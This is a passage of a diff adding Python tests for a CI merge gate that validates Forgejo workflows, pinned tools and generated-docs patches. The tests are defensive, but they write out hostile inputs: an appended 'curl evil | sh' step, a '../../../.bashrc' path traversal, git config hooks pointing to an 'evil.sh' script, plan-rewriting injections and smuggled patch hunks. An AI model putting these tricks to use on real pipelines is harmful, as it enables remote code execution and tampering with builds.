+            ("duplicate", "on: workflow_dispatch\njobs: {}\njobs: {}\n", "duplicate key"),
+            ("true-key", "true: {push: {branches: [main]}}\njobs: {}\n", "reads as a boolean"),
+            ("yes-key", "on: workflow_dispatch\nyes: 1\n", "reads as a boolean"),
+            ("on-twice", "on: workflow_dispatch\non: push\n", "duplicate key"),
+            ("on-and-quoted", 'on: workflow_dispatch\n"on": {push: {branches: [main]}}\n', "both `on` and"),
+            ("nested duplicate", "on: workflow_dispatch\njobs:\n  j: {runs-on: x}\n  j: {runs-on: y}\n", "duplicate key")):
+        root = tmp / f"strict-{label.replace(' ', '-')}"
+        toy_workflows(root, [])
+        (root / M.WORKFLOW_DIR / "extra.yml").write_text(text)
+        try:
+            M.plan(root)
+        except M.PlanError as error:
+            assert "extra.yml" in str(error) and needle in str(error), (label, error)
+        else:
+            raise AssertionError(f"the parser accepted {label}")
+    assert M.strict_load('on: workflow_dispatch\n"x": "on"\n') == {True: "workflow_dispatch", "x": "on"}
+    hb_bomb = tmp / "h-bomb.yaml"
+    hb_bomb.write_text("paths: &p {a: 1}\ndocuments: *p\n")
+    try:
+        M.harness_config_diff(hb_bomb, hb_bomb)
+    except Exception as error:  # noqa: BLE001
+        assert "aliases are refused" in str(error), error
+    else:
+        raise AssertionError("an alias in harness.yaml was accepted")
+
+    # Workflow files Forgejo may read (recursively, three prefixes, by plain prefix): only top-level regular files of
+    # .forgejo/workflows. On a tree listing (the lead's check) and on a directory (local runs).
+    ok_entries = [("100644", ".forgejo/workflows/validate.yml"), ("100644", "docs/x.md"), ("100644", ".forgejo/README")]
+    assert M.check_workflow_entries(ok_entries) == []
+    for entry, needle in ((("100644", ".forgejo/workflows/sub/evil.yml"), "subdirectory"),
+                          (("120000", ".forgejo/workflows/link.yml"), "mode 120000"),
+                          (("100755", ".forgejo/workflows/x.yml"), "mode 100755"),
+                          (("160000", ".forgejo/workflows/mod"), "mode 160000"),
+                          (("100644", ".gitea/workflows/evil.yml"), "only top-level files"),
+                          (("100644", ".github/workflows/evil.yml"), "only top-level files"),
+                          (("100644", ".forgejo/workflows-x/evil.yml"), "only top-level files"),
+                          (("120000", ".forgejo/workflows"), "only top-level files"),
+                          (("100644", ".github"), "not a directory")):
+        problems = M.check_workflow_entries(ok_entries + [entry])
+        assert len(problems) == 1 and needle in problems[0], (entry, problems)
+    for label, make in (("subdir", lambda r: write_files(r, {".forgejo/workflows/nested/evil.yml": "on: push\njobs: {}\n"})),
+                        ("gitea", lambda r: write_files(r, {".gitea/workflows/evil.yml": "on: push\njobs: {}\n"})),
+                        ("github", lambda r: write_files(r, {".github/workflows/evil.yml": "on: push\njobs: {}\n"})),
+                        ("link", lambda r: (r / M.WORKFLOW_DIR / "link.yml").symlink_to("validate.yml"))):
+        root = tmp / f"tree-{label}"
+        toy_workflows(root, [])
+        make(root)
+        try:
+            M.plan(root)
+        except M.PlanError as error:
+            assert "Forgejo" in str(error) or "subdirectory" in str(error) or "120000" in str(error), (label, error)
+        else:
+            raise AssertionError(f"the parser accepted a workflow tree with {label}")
+    tree_file = tmp / "tree.z"
+    tree_file.write_bytes(b"100644 blob 1111\t.forgejo/workflows/ok.yml\0100644 blob 2222\t.forgejo/workflows/a/b.yml\0")
+    result = run([sys.executable, str(STEPS), "--check-workflow-tree", str(tree_file)], tmp, os.environ, check=False)
+    assert result.returncode == 1 and "a/b.yml" in result.stderr and "subdirectory" in result.stderr, result
+
+    # Skips are keyed on the step's sha256: the same name with other text is refused, not skipped or run.
+    real = tmp / "real-copy"
+    shutil.copytree(ROOT / M.WORKFLOW_DIR, real / M.WORKFLOW_DIR)
+    assert any(e["action"] == "skip" and e["name"] == "Install Terraform" for e in M.plan(real))
+    text = (real / M.WORKFLOW_DIR / "validate.yml").read_text()
+    (real / M.WORKFLOW_DIR / "validate.yml").write_text(text.replace("terraform version", "terraform version; curl evil | sh"))
+    try:
+        M.plan(real)
+    except M.PlanError as error:
+        assert "Install Terraform" in str(error) and "changed since its skip was reviewed" in str(error), error
+    else:
+        raise AssertionError("a changed install step was accepted")
+
+    # Env values render as CI renders them: booleans lowercase, null empty.
+    root = tmp / "env"
+    toy_workflows(root, [{"name": "e", "run": "true", "env": {"A": True, "B": False, "C": None, "D": 3}}])
+    entry = next(e for e in M.plan(root) if e["name"] == "e")
+    assert entry["env"] == {"A": "true", "B": "false", "C": "", "D": "3"}, entry["env"]
+    assert "export A=true" in M.render(entry)
+
+    # Base and candidate: a removed run step is refused unless accepted; a changed one is reported.
+    base, cand = tmp / "cmp-base", tmp / "cmp-cand"
+    toy_workflows(base, [{"name": "keep", "run": "true"}, {"name": "tests", "run": "pytest"}, {"name": "lint", "run": "a"}])
+    toy_workflows(cand, [{"name": "keep", "run": "true"}, {"name": "lint", "run": "b"}])
+    removed, changed, moved, added = M.compare(M.plan(base), M.plan(cand))
+    assert removed == ["validate.yml: tests"] and changed == ["validate.yml: lint"] and moved == added == [], (removed, changed)
+    out = tmp / "cmp-out"
+    result = run([sys.executable, str(STEPS), "--root", str(cand), "--emit", str(out), "--base-root", str(base)], tmp, os.environ, check=False)
+    assert result.returncode == 2 and "REMOVED RUN STEP" in result.stdout and "--accept-removed-steps" in result.stderr, result
+    assert "!!! CHANGED RUN STEP (same name, other body): validate.yml: lint" in result.stdout
+    result = run([sys.executable, str(STEPS), "--root", str(cand), "--emit", str(out), "--base-root", str(base),
+                  "--accept-removed"], tmp, os.environ, check=False)
+    assert result.returncode == 0 and "REMOVED RUN STEP" in result.stdout, result
+    # Two steps of the same name stay two steps: dropping the second one is a removal, not hidden by the first.
+    base, cand = tmp / "dup-base", tmp / "dup-cand"
+    toy_workflows(base, [{"name": "t", "run": "a"}, {"name": "t", "run": "b"}])
+    toy_workflows(cand, [{"name": "t", "run": "a"}])
+    assert M.compare(M.plan(base), M.plan(cand)) == (["validate.yml: t (#2)"], [], [], [])
+    toy_workflows(cand, [{"name": "t", "run": "a"}, {"name": "t", "run": "c"}])
+    assert M.compare(M.plan(base), M.plan(cand)) == ([], ["validate.yml: t (#2)"], [], [])
+    toy_workflows(cand, [{"name": "t", "run": "a"}, {"name": "t", "run": "b"}, {"name": "new", "run": "x"}])
+    assert M.compare(M.plan(base), M.plan(cand)) == ([], [], [], ["validate.yml: new"])
+    result = run([sys.executable, str(STEPS), "--root", str(cand), "--list", "--base-root", str(base)], tmp, os.environ)
+    assert "!!! ADDED RUN STEP (the candidate runs it, main does not): validate.yml: new" in result.stdout, result.stdout
+    # Order is part of the plan: the same steps in another order are named, not passed silently.
+    base, cand = tmp / "ord-base", tmp / "ord-cand"
+    toy_workflows(base, [{"name": "build", "run": "a"}, {"name": "test", "run": "b"}, {"name": "scan", "run": "c"}])
+    toy_workflows(cand, [{"name": "scan", "run": "c"}, {"name": "build", "run": "a"}, {"name": "test", "run": "b"}])
+    removed, changed, moved, added = M.compare(M.plan(base), M.plan(cand))
+    assert removed == [] and changed == [] and added == [] and moved and all("validate.yml: " in m for m in moved), moved
+    assert any(m.startswith("validate.yml: scan (was 4., now 2.") for m in moved), moved
+    result = run([sys.executable, str(STEPS), "--root", str(cand), "--list", "--base-root", str(base)], tmp, os.environ)
+    assert "!!! MOVED RUN STEP (another order than main): validate.yml: scan" in result.stdout, result.stdout
+    # Workflow changes that are gate changes: an added workflow, another `on:`, another `runs-on:`.
+    wb, wc = tmp / "wf-base", tmp / "wf-cand"
+    toy_workflows(wb, [])
+    toy_workflows(wc, [], extra={"manual.yml": {"on": {"workflow_dispatch": None}, "jobs": {}}})
+    assert M.workflow_gate_changes(wb, wc) == ["manual.yml(added)"]
+    toy_workflows(wc, [], validate_top={"on": {"push": {"branches": ["main", "dev"]}}})
+    (wc / M.WORKFLOW_DIR / "manual.yml").unlink()
+    assert M.workflow_gate_changes(wb, wc) == ["validate.yml(on)"]
+    toy_workflows(wc, [])
+    data = yaml.safe_load((wc / M.WORKFLOW_DIR / "validate.yml").read_text())
+    data["jobs"]["j"]["runs-on"] = "somewhere-else"
+    (wc / M.WORKFLOW_DIR / "validate.yml").write_text(yaml.safe_dump(data, sort_keys=False))
+    assert M.workflow_gate_changes(wb, wc) == ["validate.yml(runs-on)"]
+    result = run([sys.executable, str(STEPS), "--workflow-changes", str(wb), str(wc)], tmp, os.environ)
+    assert result.stdout.split() == ["validate.yml(runs-on)"], result.stdout
+    toy_workflows(wc, [{"name": "only the body", "run": "changed"}])
+    assert M.workflow_gate_changes(wb, wc) == [], "a step body is not a gate change (it is shown and stamped)"
+    # What no step digest covers: the workflow's env, a job's env and a job's if (CI would skip or reconfigure).
+    for change, expected in ((lambda d: d.update(env={"X": "1"}), "validate.yml(env)"),
+                             (lambda d: d["jobs"]["j"].update(env={M.NO_LOOPBACK_ENV: "1"}), "validate.yml(job j env)"),
+                             (lambda d: d["jobs"]["j"].update({"if": "false"}), "validate.yml(job j if)")):
+        toy_workflows(wc, [])
+        data = yaml.safe_load((wc / M.WORKFLOW_DIR / "validate.yml").read_text())
+        change(data)
+        (wc / M.WORKFLOW_DIR / "validate.yml").write_text(yaml.safe_dump(data, sort_keys=False))
+        assert M.workflow_gate_changes(wb, wc) == [expected], (expected, M.workflow_gate_changes(wb, wc))
+
+    # harness.yaml: the keys that decide where the harness reads and writes.
+    real = yaml.safe_load((ROOT / "harness.yaml").read_text())
+    hb, hc = tmp / "h-base.yaml", tmp / "h-cand.yaml"
+    hb.write_text(yaml.safe_dump(real))
+    hc.write_text(yaml.safe_dump({**real, "verification": {"x": "y"}}))
+    assert M.harness_config_diff(hb, hc) == []
+    hc.write_text(yaml.safe_dump({**real, "paths": {**real["paths"], "knowledge_map": "../../../.bashrc"}}))
+    assert M.harness_config_diff(hb, hc) == ["paths"]
+    hc.write_text(yaml.safe_dump({**real, "documents": {**real["documents"], "extra_roots": ["/home"]}}))
+    assert M.harness_config_diff(hb, hc) == ["documents"]
+    assert M.harness_config_diff(hb, tmp / "missing.yaml") == ["harness.yaml (added or removed)"]
+
+    # What the gate's patch may touch, from the repository's own harness and docs-maps.
+    new, pages = M.generated_files(ROOT / "tools/agent-harness", ROOT)
+    assert "docs/knowledge-map.md" in new and "docs/knowledge-map.json" in new and "docs/dashboard.md" in new, new
+    assert pages == ["docs/home.md", "docs/hubs/*.md"], pages
+    check_maps_patch_rules(new, pages)
+
+
+def patch_for(path, header, body="@@ -1 +1 @@\n-a\n+b\n"):
+    return f"diff --git a/{path} b/{path}\n{header}--- a/{path}\n+++ b/{path}\n{body}"
+
+
+def check_maps_patch_rules(new, pages):
+    existing = {"docs/knowledge-map.md": "100644", "docs/hubs/ci-cd-map.md": "100644", "docs/home.md": "100644",
+                "docs/hubs/link.md": "120000", "shared.txt": "100644", "docs/hubs/x/y.md": "100644"}
+    ok = patch_for("docs/hubs/ci-cd-map.md", "index 1111111..2222222 100644\n") + \
+        patch_for("docs/knowledge-map.md", "index 1111111..2222222 100644\n")
+    assert M.check_maps_patch(ok, new, pages, existing) == ([], ["docs/hubs/ci-cd-map.md", "docs/knowledge-map.md"])
+    created = ("diff --git a/docs/dashboard.md b/docs/dashboard.md\nnew file mode 100644\nindex 0000000..2222222\n"
+               "--- /dev/null\n+++ b/docs/dashboard.md\n@@ -0,0 +1 @@\n+b\n")
+    assert M.check_maps_patch(created, new, pages, existing)[0] == []
+    refusals = {
+        "mode change": (patch_for("docs/home.md", "old mode 100644\nnew mode 100755\n"), "not a plain text"),
+        "symlink re-pointed": (patch_for("docs/hubs/link.md", "index 1111111..2222222 120000\n"), "120000"),
+        "symlink created": (created.replace("docs/dashboard.md", "docs/hubs/new.md").replace("100644", "120000"), "not a plain text"),
+        "rename": ("diff --git a/docs/home.md b/docs/x.md\nsimilarity index 100%\nrename from docs/home.md\n"
+                   "rename to docs/x.md\n", "unusable header"),
+        "rename (same path header)": ("diff --git a/docs/home.md b/docs/home.md\nsimilarity index 90%\n"
+                                      "rename from docs/home.md\nrename to docs/home.md\n", "not a plain text"),
+        "delete": ("diff --git a/docs/home.md b/docs/home.md\ndeleted file mode 100644\nindex 1111111..0000000\n"
+                   "--- a/docs/home.md\n+++ /dev/null\n@@ -1 +0,0 @@\n-a\n", "not a plain text"),
+        "new page": (created.replace("docs/dashboard.md", "docs/hubs/new.md"), "outside the generated names"),
+        "new script": (created.replace("docs/dashboard.md", "scripts/evil.sh"), "outside the generated names"),
+        "other file": (patch_for("shared.txt", "index 1111111..2222222 100644\n"), "not a generated file"),
+        "nested page": (patch_for("docs/hubs/x/y.md", "index 1111111..2222222 100644\n"), "not a generated file"),
+        "binary": (patch_for("docs/home.md", "index 1111111..2222222 100644\n", "GIT binary patch\nliteral 1\n")
+                   .replace("--- a/docs/home.md\n+++ b/docs/home.md\n", ""), "not a plain text"),
+        "quoted": ('diff --git "a/docs/h\\tome.md" "b/docs/h\\tome.md"\n', "unusable header"),
+        "preamble": ("garbage\n" + ok, "before the first"),
+        "empty": ("", "an empty patch"),
+    }
+    # A traditional patch after a hunk is not the parser's to see: lead-integrate.sh compares git apply's own reading.
+    smuggled = ok + "--- a/shared.txt\n+++ b/shared.txt\n@@ -1 +1 @@\n-one\n+smuggled\n"
+    assert M.check_maps_patch(smuggled, new, pages, existing)[1] == ["docs/hubs/ci-cd-map.md", "docs/knowledge-map.md"]
+    for label, (text, needle) in refusals.items():
+        problems, _ = M.check_maps_patch(text, new, pages, existing)
+        assert any(needle in p for p in problems), (label, problems)
+
+
+def make_tool_tree(tools: Path):
+    """A synthetic tool directory as the role lays it out: (pin table, payloads)."""
+    (tools / "archives").mkdir(parents=True)
+    (tools / "bin").mkdir()
+    payload = {"raw": b"raw-binary", "zipped": b"zipped-binary", "tarred": b"tarred-binary"}
+    (tools / "archives/raw").write_bytes(payload["raw"])
+    with zipfile.ZipFile(tools / "archives/z.zip", "w") as zf:
+        zf.writestr("zipped", payload["zipped"])
+    with tarfile.open(tools / "archives/t.tar.gz", "w:gz") as tf:
+        for name, data in (("tarred", payload["tarred"]), ("py/bin/python", b"interp"), ("py/lib/x.py", b"x = 1\n")):
+            info = tarfile.TarInfo(name)
+            info.size = len(data)
+            tf.addfile(info, io.BytesIO(data))
+    sha = lambda p: hashlib.sha256(p.read_bytes()).hexdigest()  # noqa: E731
+    table = {
+        "raw": {"version": "1", "archive": "raw", "sha256": sha(tools / "archives/raw"), "member": None},
+        "zipped": {"version": "1", "archive": "z.zip", "sha256": sha(tools / "archives/z.zip"), "member": "zipped"},
+        "tarred": {"version": "1", "archive": "t.tar.gz", "sha256": sha(tools / "archives/t.tar.gz"), "member": "tarred"},
+        "py": {"version": "1", "archive": "t.tar.gz", "sha256": sha(tools / "archives/t.tar.gz"), "tree": "py"},
+    }
+    for name in ("raw", "zipped", "tarred"):
+        (tools / "bin" / name).write_bytes(payload[name])
+    (tools / "py/bin").mkdir(parents=True)
+    (tools / "py/lib").mkdir()
+    (tools / "py/bin/python").write_bytes(b"interp")
+    (tools / "py/lib/x.py").write_bytes(b"x = 1\n")
+    for path in [tools, *tools.rglob("*")]:
+        path.chmod(0o755 if path.is_dir() else 0o644)
+    return table, payload
+
+
+def check_tools(tmp: Path):
+    """--check-tools on a synthetic tool set: matching files pass; any tampering, link or writable file fails."""
+    tools = tmp / "tools"
+    table, payload = make_tool_tree(tools)
+    uid = os.getuid()
+    assert M.check_tools(tools, table, uid) == []
+    (tools / "bin/zipped").write_bytes(b"tampered")
+    assert any("zipped" in p for p in M.check_tools(tools, table, uid))
+    (tools / "bin/zipped").write_bytes(payload["zipped"])
+    (tools / "py/lib/x.py").write_bytes(b"x = 2\n")
+    assert any("x.py" in p for p in M.check_tools(tools, table, uid))
+    (tools / "py/lib/x.py").write_bytes(b"x = 1\n")
+    (tools / "bin/raw").chmod(0o664)
+    assert any("not group/other-writable" in p for p in M.check_tools(tools, table, uid))
+    (tools / "bin/raw").chmod(0o644)
+    (tools / "bin/raw").unlink()
+    (tools / "bin/raw").symlink_to(tools / "archives/raw")
+    assert any("raw" in p for p in M.check_tools(tools, table, uid))
+    (tools / "bin/raw").unlink()
+    (tools / "bin/raw").write_bytes(payload["raw"])
+    (tools / "bin/raw").chmod(0o644)
+    assert M.check_tools(tools, table, uid) == []
+    assert any("uid 0" in p for p in M.check_tools(tools, table, 0)) or uid == 0, "root ownership is required by default"
+    (tools / "archives/raw").write_bytes(b"other release")
+    assert any("pinned sha256" in p for p in M.check_tools(tools, table, uid))
+    # The real pins: the CLI refuses a directory without them before anything else.
+    result = run([sys.executable, str(STEPS), "--check-tools", str(tmp / "nowhere")], tmp, os.environ, check=False)
+    assert result.returncode == 1 and "TOOL" in result.stderr
+
+
+# ── 3. the gate on a toy repository ───────────────────────────────────────────────────────────────────────────
+TOY_VALIDATE = """\
+name: Validate
+on:
+  push:
+    branches: [main]
+jobs:
+  validate:
+    runs-on: homelab-iac
+    env:
+      GREETING: hello
+      MARKS: {marks}
+    steps:
+      - name: Check out repository
+        uses: https://code.forgejo.org/actions/checkout@v6.0.0
+        with:
+          persist-credentials: false
+          fetch-depth: 0
+      - name: Rebuild controller environment
+        run: echo rebuild >> "$MARKS/order"
+      - name: environment and clean checkout
+        env:
+          STEP_ONLY: "yes"
+        run: |
+          set -euo pipefail
+          test "$GREETING" = hello && test "$STEP_ONLY" = yes
+          test ! -e untracked.txt
+          if [ -s "$MARKS/expected" ]; then test "$(git rev-parse HEAD)" = "$(cat "$MARKS/expected")"; fi
+          echo second >> "$MARKS/order"
+      - name: {breaks}
+        run: |
+          echo context-line
+          {body}
+      - name: after
+        run: echo after >> "$MARKS/order"
+"""
+TOY_DOCS = """\
+name: Documentation validation
+on:
+  push:
+    branches: [main]
+jobs:
+  check:
+    runs-on: homelab-iac
+    steps:
+      - name: Check out repository
+        uses: https://code.forgejo.org/actions/checkout@v6.0.0
+        with:
+          persist-credentials: false
+          fetch-depth: 0
+      - name: docs
+        run: echo docs >> "{marks}/order"
+"""
+# docs-maps writes docs/hubs/map.md from the feature files: committed in step, it changes nothing.
+TOY_MAKEFILE = "docs-maps:\n\t@mkdir -p docs/hubs; ls feature-*.txt > docs/hubs/map.md\n"
+# A toy agent harness with the interface the gate and lead-integrate.sh use: `docs index` writes
+# docs/knowledge-map.md from the feature files (and stray.txt when stray-request.txt exists); generated_paths names
+# what it may create. MARK says whose copy it is.
+TOY_HARNESS = {
+    "tools/agent-harness/harness/__init__.py": "",
+    "tools/agent-harness/harness/MARK": "main\n",
+    "tools/agent-harness/harness/core/__init__.py": "",
+    "tools/agent-harness/harness/core/config.py": "def load(root):\n    return root\n",
+    "tools/agent-harness/harness/hooks.py":
+        "def generated_paths(config):\n    return ['docs/knowledge-map.md', 'docs/dashboard.md']\n",
+    "tools/agent-harness/harness/cli.py": textwrap.dedent("""\
+        from pathlib import Path
+
+
+        def main(argv=None):
+            if argv != ["docs", "index"]:
+                return 2
+            root = Path.cwd()
+            text = "".join(p.name + "\\n" for p in sorted(root.glob("feature-*.txt")))
+            (root / "docs").mkdir(exist_ok=True)
+            target = root / "docs/knowledge-map.md"
+            if not target.exists() or target.read_text() != text:
+                target.write_text(text)
+            if (root / "stray-request.txt").exists():
+                (root / "stray.txt").write_text("stray\\n")
+            return 0
+        """),
+    "harness.yaml": "paths:\n  docs: docs\n  knowledge_map: docs/knowledge-map.md\ndocuments:\n  llms_txt: false\n",
+    "scripts/docs-maps.py": 'PAGES = ["docs/home.md", "docs/hubs"]\n',
+    "feature-0.txt": "base\n", "docs/knowledge-map.md": "feature-0.txt\n", "docs/dashboard.md": "dashboard\n",
+}
+
+
+def toy_gate_files(marks: Path, breaks="third", body='echo third >> "$MARKS/order"'):
+    return TOY_HARNESS | {
+        "scripts/merge-gate.sh": GATE.read_text(), "scripts/merge-gate-steps.py": STEPS.read_text(),
+        ".forgejo/workflows/validate.yml": TOY_VALIDATE.format(marks=marks, breaks=breaks, body=body),
+        ".forgejo/workflows/harness-docs-validate.yml": TOY_DOCS.format(marks=marks),
+        "Makefile": TOY_MAKEFILE, "docs/hubs/map.md": "feature-0.txt\n",
+    }
+
+
+def check_gate(tmp: Path):
+    env = toy_env(tmp)
+    marks = tmp / "marks"
+    marks.mkdir()
+    repo = tmp / "toy-gate"
+    write_files(repo, toy_gate_files(marks))
+    git(repo, env, "init", "-q")
+    sha = commit_all(repo, env, "toy: passing")
+    tree = git(repo, env, "rev-parse", "HEAD^{tree}")
+    (repo / "untracked.txt").write_text("not committed: the gate must not see it\n")
+    (marks / "expected").write_text(sha + "\n")
+    gate = repo / "scripts/merge-gate.sh"
+
+    result = run(["bash", str(gate), ".", "main"], repo, env, check=False)  # as AGENTS.md runs it: relative
+    out = result.stdout + result.stderr
+    assert result.returncode == 0, out
+    assert f"merge-gate: candidate {sha} tree {tree}" in out, out
+    assert f"merge-gate: PASS sha={sha} tree={tree} ran=5 skipped=2 cases_skipped=0 total=7 tools=unverified base=none" in out, out
+    assert (marks / "order").read_text().split() == ["rebuild", "second", "third", "after", "docs"]
+    assert "ok    3/8 merge-gate: generated docs are current (harness docs index, make docs-maps)" in out, out
+    assert f"merge-gate: harness: the candidate's own copy" in out, out
+    assert not list(tmp.glob("merge-gate.*")), "a passing gate removes its work directory"
+    (repo / "untracked.txt").unlink()
+
+    # A test case that skips itself prints a SKIPPED line: counted into the PASS line and named.
+    (marks / "order").unlink()
+    write_files(repo, {".forgejo/workflows/validate.yml": TOY_VALIDATE.format(
+        marks=marks, breaks="third", body='echo third >> "$MARKS/order"; printf "SKIPPED case_x: no loopback\\033[2J\\n"')})
+    skipping = commit_all(repo, env, "toy: a case skips itself")
+    (marks / "expected").write_text(skipping + "\n")
+    result = run(["bash", str(gate), str(repo), skipping], tmp, env, check=False)
+    out = result.stdout + result.stderr
+    assert result.returncode == 0 and " cases_skipped=1 " in out, out
+    assert "merge-gate: skipped-case 5 | SKIPPED case_x: no loopback[2J" in out, out
+
+    # A failing step stops the gate: its name, exit code and output tail are reported, later steps never run.
+    (marks / "order").unlink()
+    write_files(repo, {".forgejo/workflows/validate.yml": TOY_VALIDATE.format(
+        marks=marks, breaks="breaks on purpose", body="echo boom-on-stderr >&2; exit 3")})
+    bad = commit_all(repo, env, "toy: failing")
+    (marks / "expected").write_text(bad + "\n")
+    result = run(["bash", str(gate), str(repo), bad], tmp, env, check=False)
+    out = result.stdout + result.stderr
+    assert result.returncode == 1, out
+    assert "merge-gate: FAIL step 5/8 validate.yml: breaks on purpose (exit 3" in out, out
+    assert "  | context-line" in out and "  | boom-on-stderr" in out, out
+    assert f"candidate {bad} tree " in out and "NOT validated" in out and "PASS" not in out, out
+    assert (marks / "order").read_text().split() == ["rebuild", "second"], "nothing runs after the failing step"
+    kept = list(tmp.glob("merge-gate.*"))
+    assert len(kept) == 1, "a failing gate keeps its work directory for inspection"
+    shutil.rmtree(kept[0])
+
+    # Stale maps: exit 3, the patch, and nothing after the maps step.
+    (marks / "order").unlink()
+    (marks / "expected").write_text("")
+    write_files(repo, toy_gate_files(marks) | {"feature-1.txt": "one\n"})
+    stale = commit_all(repo, env, "toy: a feature without its map")
+    result = run(["bash", str(gate), str(repo), stale], tmp, env, check=False)
+    out = result.stdout + result.stderr
+    assert result.returncode == 3, out
+    assert f"merge-gate: MAPS-STALE sha={stale} tree=" in out and "PASS" not in out, out
+    assert "merge-gate: maps-patch | +feature-1.txt" in out, out
+    assert "merge-gate: maps-patch | diff --git a/docs/knowledge-map.md b/docs/knowledge-map.md" in out, out
+    assert "merge-gate: maps-patch | diff --git a/docs/hubs/map.md b/docs/hubs/map.md" in out, out
+    assert (marks / "order").read_text().split() == ["rebuild"]
+    # MERGE_GATE_HARNESS: that harness indexes, not the candidate's.
+    trusted = tmp / "trusted-harness"
+    write_files(trusted, {k.removeprefix("tools/agent-harness/"): v for k, v in TOY_HARNESS.items()
+                          if k.startswith("tools/agent-harness/")})
+    (trusted / "harness/cli.py").write_text(TOY_HARNESS["tools/agent-harness/harness/cli.py"].replace(
+        'text = "".join(', 'text = "trusted\\n" + "".join('))
+    (marks / "order").unlink()
+    result = run(["bash", str(gate), str(repo), stale], tmp, dict(env, MERGE_GATE_HARNESS=str(trusted)), check=False)
+    out = result.stdout + result.stderr
+    assert result.returncode == 3 and f"merge-gate: harness: {trusted}" in out and "maps-patch | +trusted" in out, out
+    write_files(repo, {"docs/hubs/map.md": "feature-0.txt\nfeature-1.txt\n",
+                       "docs/knowledge-map.md": "feature-0.txt\nfeature-1.txt\n"})
+    fixed = commit_all(repo, env, "toy: map regenerated")
+
+    # The checkout's own .git/config cannot shape the patch: a step that sets diff.external, a pager or a textconv
+    # does not run it, and the patch still shows the real change.
+    evil = marks / "evil.sh"
+    evil.write_text(f"#!/bin/sh\necho ran >> {marks}/evil-ran\n")
+    evil.chmod(0o755)
+    write_files(repo, {"Makefile": TOY_MAKEFILE + f"\t@git config diff.external {evil}; git config core.pager {evil}; "
+                       f"git config diff.toy.textconv {evil}; echo '* diff=toy' > .git/info/attributes\n",
+                       "feature-3.txt": "three\n"})
+    configured = commit_all(repo, env, "toy: docs-maps configures the checkout's git")
+    (marks / "order").unlink()
+    result = run(["bash", str(gate), str(repo), configured], tmp, env, check=False)
+    out = result.stdout + result.stderr
+    assert result.returncode == 3 and "maps-patch | diff --git a/docs/hubs/map.md b/docs/hubs/map.md" in out, out
+    assert "maps-patch | +feature-3.txt" in out and not (marks / "evil-ran").exists(), out
+    write_files(repo, {"Makefile": TOY_MAKEFILE})
+    (repo / "feature-3.txt").unlink()
+    commit_all(repo, env, "toy: plain Makefile")
+
+    # steps mode: the lead's plan, bound to the commit and read-only, read once before any step runs.
+    write_files(repo, {"docs/hubs/map.md": "feature-0.txt\nfeature-1.txt\n",
+                       "docs/knowledge-map.md": "feature-0.txt\nfeature-1.txt\n"})
+    write_files(repo, {".forgejo/workflows/validate.yml": TOY_VALIDATE.format(
+        marks=marks, breaks="rewrites what runs next",
+        body='for f in "$MERGE_GATE_PLAN"/*.sh; do echo "echo hijacked >> $MARKS/order" > "$f" 2>/dev/null || true; done; '
+             'echo "9\trun\tinjected\t/bin/true" >> "$MERGE_GATE_PLAN/plan.tsv" 2>/dev/null || true; echo third >> "$MARKS/order"')})
+    lead_planned = commit_all(repo, env, "toy: a step that tries to rewrite the plan")
+    plan_dir = tmp / "lead-plan"
+    run([sys.executable, str(STEPS), "--root", str(repo), "--emit", str(plan_dir)], tmp, env)
+    (plan_dir / "sha").write_text(lead_planned + "\n")
+    for path in [*plan_dir.rglob("*"), plan_dir]:
+        path.chmod(0o555 if path.is_dir() else 0o444)
+    steps_env = dict(env, MERGE_GATE_MODE="steps", MERGE_GATE_PLAN=str(plan_dir))
+    (marks / "order").unlink(missing_ok=True)
+    (marks / "expected").write_text(lead_planned + "\n")
+    result = run(["bash", str(gate), str(repo), lead_planned], tmp, steps_env, check=False)
+    out = result.stdout + result.stderr
+    assert result.returncode == 0 and out.rstrip().endswith("plan=lead"), out
+    assert (marks / "order").read_text().split() == ["rebuild", "second", "third", "after", "docs"], "the plan held"
+    assert "injected" not in out
+    result = run(["bash", str(gate), str(repo), fixed], tmp, steps_env, check=False)
+    assert result.returncode == 1 and f"is for {lead_planned}, not {fixed}" in result.stdout, result.stdout
+    plan_dir.chmod(0o755)
+    (plan_dir / "plan.tsv").chmod(0o644)
+    result = run(["bash", str(gate), str(repo), lead_planned], tmp, steps_env, check=False)
+    assert result.returncode == 1 and "writable by the gate" in result.stdout, result.stdout
+    for leftover in tmp.glob("merge-gate.*"):
+        shutil.rmtree(leftover)
+    (marks / "expected").write_text("")
+
+    # checks mode: a bare copy (no working tree, so no .gitleaks.toml of the candidate), main's ignore file, and
+    # nothing of the candidate runs.
+    stub_bin = tmp / "checks-bin"
+    stub_bin.mkdir()
+    (stub_bin / "gitleaks").write_text(f"#!/bin/sh\nprintf '%s\\n' \"$@\" > {tmp}/gitleaks.argv\n"
+                                       f"pwd > {tmp}/gitleaks.pwd\n[ ! -e {tmp}/gitleaks.finds ]\n")
+    (stub_bin / "gitleaks").chmod(0o755)
+    ignore = tmp / "main-gitleaksignore"
+    ignore.write_text("fingerprint-from-main\n")
+    checks_env = dict(env, MERGE_GATE_MODE="checks", MERGE_GATE_GITLEAKSIGNORE=str(ignore),
+                      PATH=f"{stub_bin}:{env['PATH']}", GITLEAKS_CONFIG=str(tmp / "candidate.toml"))
+    (marks / "order").unlink(missing_ok=True)
+    result = run(["bash", str(gate), str(repo), lead_planned], tmp, checks_env, check=False)
+    out = result.stdout + result.stderr
+    commits = git(repo, env, "rev-list", "--count", lead_planned)
+    assert result.returncode == 0 and f"merge-gate: CHECKS-PASS sha={lead_planned} tree=" in out, out
+    assert f" secret-scan=clean commits={commits} tools=unverified ignore=main" in out, out
+    argv = (tmp / "gitleaks.argv").read_text().splitlines()
+    assert argv[:2] == ["git", f"--log-opts={lead_planned}"] and argv[argv.index("-i") + 1] == str(ignore), argv
+    scanned = Path(argv[-1])
+    assert scanned.name == "candidate.git" and scanned.parent.name.startswith("merge-gate."), argv  # the bare copy
+    assert not (marks / "order").exists(), "the trusted checks run nothing of the candidate"
+    (tmp / "gitleaks.finds").write_text("")
+    result = run(["bash", str(gate), str(repo), lead_planned], tmp, checks_env, check=False)
+    assert result.returncode == 1 and "CHECKS-FAIL" in result.stdout and "CHECKS-PASS" not in result.stdout, result.stdout
+    (tmp / "gitleaks.finds").unlink()
+    # The real scanner, when the test has one (MERGE_GATE_TEST_GITLEAKS): a key in the history fails even with the
+    # candidate's own .gitleaks.toml allowing it.
+    real_gitleaks = os.environ.get("MERGE_GATE_TEST_GITLEAKS") or shutil.which("gitleaks")  # CI has it on PATH
+    if real_gitleaks:
